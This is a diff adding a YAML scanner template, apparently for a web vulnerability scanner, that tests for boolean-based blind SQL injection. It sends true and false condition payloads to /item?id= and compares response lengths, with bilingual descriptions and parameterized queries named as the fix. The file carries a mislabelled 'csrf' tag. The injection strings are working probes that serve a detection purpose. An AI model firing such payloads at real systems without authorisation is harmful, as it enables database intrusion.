@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-go-2504
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/item?id=1'' AND ''1''=''1'' -- '
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: '第一步（真条件）：1'' AND ''1''=''1'' -- '
+    ExecuteCondition: ""
+  - Method: GET
+    Url: '/item?id=1'' AND ''1''=''2'' -- '
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: '第二步（假条件）：1'' AND ''1''=''2'' -- '
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: expr
+    ResponseIndex: 1
+    Target: body
+    Condition: ""
+    Content: abs(sub(len(GetRespBody(0)), len(GetRespBody(1)))) > 20
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SQL 布尔盲注 - 注释闭合
+    Description: |-
+      注释闭合布尔盲注
+      真条件 `1' AND '1'='1' -- ` 与假条件 `1' AND '1'='2' -- ` 两次响应的**响应体长度差**超过 20 字节即判定。
+      【为什么比长度】布尔盲注没有回显，真假条件的差异只体现在页面内容上；长度差是其中最稳的信号（无需知道页面具体结构）。
+      页面含随机内容（时间戳、广告、CSRF token）时长度天然抖动，会误报——阈值不宜过小；端点/参数名按示例写死，需按实际调整。
+      本模版由 Go 热加载 POC 迁移而来（2026-09-20）：同一批检测逻辑改用 yaml 引擎实现，加载与执行都不再经过 yaegi 解释器。
+    Solution: 参数化查询
+    AffectedProducts: 存在布尔盲注的应用（示例端点 /item?id=）
+  en:
+    Name: SQL Boolean Blind Injection - Comment Closure
+    Description: |-
+      Boolean-based blind SQL injection with comment closure
+      The condition is met when the **response body length difference** between the responses to the true condition `1' AND '1'='1' -- ` and the false condition `1' AND '1'='2' -- ` exceeds 20 bytes.
+      [Why compare by length] Boolean blind injection has no direct output; the difference between true and false conditions only manifests in the page content. The response length difference is the most stable of these signals (no knowledge of the specific page structure is required).
+      When the page contains random content (timestamps, advertisements, CSRF tokens), the length naturally fluctuates and can cause false positives - the threshold should not be set too small. Endpoints/parameter names are hardcoded as in the examples and need to be adjusted for the actual target.
+      Migrated from Go hot-load POC (2026-09-20): the same batch of detection logic was reimplemented with the yaml engine; loading and execution no longer go through the yaegi interpreter.
+    Solution: Use parameterized queries
+    AffectedProducts: Applications with boolean-based blind injection (example endpoint /item?id=)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://owasp.org/www-community/vulnerabilities/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
